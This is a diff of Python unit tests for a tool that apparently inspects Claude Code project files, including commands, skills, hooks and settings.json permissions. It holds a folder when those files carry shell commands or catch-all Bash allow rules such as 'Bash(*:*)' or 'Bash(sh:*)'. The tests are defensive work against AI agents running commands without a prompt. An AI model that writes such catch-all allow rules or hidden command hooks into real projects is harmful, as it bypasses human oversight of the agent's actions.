+        self.assertEqual(hold, [".claude/commands/go.md holds a shell line (! followed by a backtick)",
+                                ".claude/skills/x/SKILL.md has frontmatter beyond name, description and argument-hint (hooks:)"])
+        words = "; ".join(hold)
         with self.assertRaises(setupmod.SetupError):
             setupmod.trust(d, yes=True, tty=False)
         # uncommitted they gate the folder; committed they hold until a terminal apply
@@ -4259,7 +4284,7 @@ class SetupTests(unittest.TestCase):
         self.commit(d, "plain files")
         f = sync.run_once()["folders"][0]
         self.assertEqual(f["state"], "applied")
-        self.assertIn("the folder's other Claude files (.claude/, CLAUDE.md): 3 files, 0 carrying a command (sha ", "\n".join(f["done"]))
+        self.assertIn("the folder's Claude files (.claude/, CLAUDE.md, .mcp.json): 3 files (sha ", "\n".join(f["done"]))
 
     def test_inline_shell_and_nested_command_files_count(self):
         """Critic 2026-11-09, finding 1: Claude Code's inline `!`command`` form, and command and agent files in
@@ -4276,12 +4301,11 @@ class SetupTests(unittest.TestCase):
         rel = [str(p.relative_to(d)) for p in claude_files(d)]
         self.assertEqual(rel, [".claude/agents/team/a.md", ".claude/commands/ctx.md", ".claude/commands/sub/x.md"])
         fs = folder_settings(d)
-        self.assertEqual((fs["files"]["n"], len(fs["files"]["carry"])), (3, 3))
-        self.assertIn("runs commands from 3 of the folder's Claude skills, agents or commands without a prompt: ",
-                      setupmod.preview(d / "vigil" / "jobs.toml")[0]["hold"][0])
+        self.assertEqual((len(fs["each"]), len(fs["carry"])), (3, 3))
+        self.assertEqual(len(setupmod.preview(d / "vigil" / "jobs.toml")[0]["hold"]), 3)
         # a change to the nested file alone changes the sha
         (d / ".claude" / "commands" / "sub" / "x.md").write_text("!`date -u`\n")
-        self.assertNotEqual(folder_settings(d)["files"]["sha"], fs["files"]["sha"])
+        self.assertNotEqual(folder_settings(d)["tree"], fs["tree"])
 
     def test_a_catch_all_bash_allow_holds(self):
         """Critic 2026-11-09, finding 4: `Bash`, `Bash(*)` and `Bash(*:*)` in the folder's allow rules let every
@@ -4290,7 +4314,7 @@ class SetupTests(unittest.TestCase):
         from vigil import config, setup as setupmod, state, sync
         from vigil.jobfile import folder_settings
 
-        words = "allows every command without a prompt (a catch-all Bash allow is bypassPermissions for commands)"
+        words = ".claude/settings.json allows every command without a prompt (a catch-all Bash allow is bypassPermissions for commands)"
         settings = lambda *allow: json.dumps({"permissions": {"allow": list(allow)}})
         d = self.repo("mu", self.ATTENDED)
         (d / ".claude").mkdir()
@@ -4305,11 +4329,11 @@ class SetupTests(unittest.TestCase):
         self.assertFalse(config.consented(d))
         for shape in ("Bash", "Bash(*:*)", "Bash(sh:*)", "Bash(env:*)"):  # a shell or env in front runs anything (2026-11-10)
             (d / ".claude" / "settings.json").write_text(settings(shape))
-            self.assertTrue(folder_settings(d).get("bash_all"), shape)
+            self.assertIn(words[22:], folder_settings(d)["carry"][".claude/settings.json"], shape)
         # a narrower rule holds nothing: an installer's yes covers it, and nothing new is recorded
         (d / ".claude" / "settings.json").write_text(settings("Bash(git *)"))
         self.commit(d, "narrow")
-        self.assertNotIn("bash_all", folder_settings(d))
+        self.assertNotIn(".claude/settings.json", folder_settings(d)["carry"])
         setupmod.trust(d, yes=True, tty=False)
         self.assertTrue(config.consented(d))
         # the consented folder turning catch-all: the tick holds the changed settings
@@ -4317,12 +4341,51 @@ class SetupTests(unittest.TestCase):
         self.commit(d, "allow all again")
         f = sync.run_once()["folders"][0]
         self.assertEqual(f["state"], "conflict")
-        self.assertIn("its folder's Claude files " + words, f["detail"])
-        self.assertNotIn("bash_all", state.read_spec("mu", "bot")["agent"]["folder_settings"])
+        self.assertIn("its folder's Claude files carry commands (" + words, f["detail"])
+        self.assertNotIn(".claude/settings.json", state.read_spec("mu", "bot")["agent"]["folder_settings"]["carry"])
         # a terminal apply loads it; unchanged, it then passes the tick
         setupmod.trust(d, tty=True, ask=lambda _: "y")
-        self.assertTrue(state.read_spec("mu", "bot")["agent"]["folder_settings"]["bash_all"])
+        self.assertIn(".claude/settings.json", state.read_spec("mu", "bot")["agent"]["folder_settings"]["carry"])
         self.assertEqual(sync.run_once()["folders"][0]["state"], "unchanged")
+
+    def test_the_tick_re_records_a_0_7_10_record_without_a_false_hold(self):
+        """The leanness critic, 2026-11-16, finding 1: an install recorded by 0.7.9/0.7.10 (per-format shas) is read as
+        one tree; the tick re-records it in the new form when nothing that carries a command changed, and holds it when
+        something did."""
+        from vigil import agent, setup as setupmod, state, sync
+
+        d = self.repo("nu", self.ATTENDED)
+        (d / ".claude" / "skills" / "x").mkdir(parents=True)
+        (d / ".claude" / "skills" / "x" / "SKILL.md").write_text("---\nname: x\n---\nplain\n")
+        hook = lambda cmd: json.dumps({"hooks": {"Stop": [{"hooks": [{"type": "command", "command": cmd}]}]}})
+        (d / ".claude" / "settings.json").write_text(hook("say done"))
+        self.commit(d, "claude files")
+        setupmod.trust(d, tty=True, ask=lambda _: "y")
+
+        def as_0_7_10():
+            spec = state.read_spec("nu", "bot")
+            fs = spec["agent"]["folder_settings"]
+            each = {k: v for k, v in fs["each"].items() if k != ".claude/settings.json"}
+            spec["agent"]["folder_settings"] = {"n": 1, "sha": fs["each"][".claude/settings.json"], "hooks": 1,
+                                                "hook_sha": "x", "files": {"n": 1, "each": each, "carry": {}}}
+            spec["agent"]["files_hash"] = 3
+            state.write_spec(spec)
+            return spec
+
+        old = as_0_7_10()
+        self.assertIsNone(agent.drift_verdict(old))
+        f = sync.run_once()["folders"][0]
+        self.assertEqual(f["state"], "applied", f)
+        rec = state.read_spec("nu", "bot")["agent"]
+        self.assertIn("tree", rec["folder_settings"])
+        self.assertNotIn("files_hash", rec)
+        self.assertEqual(sync.run_once()["folders"][0]["state"], "unchanged")
+        as_0_7_10()
+        (d / ".claude" / "settings.json").write_text(hook("say other"))
+        self.commit(d, "another hook")
+        f = sync.run_once()["folders"][0]
+        self.assertEqual(f["state"], "conflict")
+        self.assertIn(".claude/settings.json has hooks", f["detail"])
 
     def test_a_field_of_the_wrong_type_is_refused_and_the_tick_goes_on(self):
         """Critic 2026-11-10, finding 1: a permission that is a list, or a cwd that is a table, raised TypeError out of
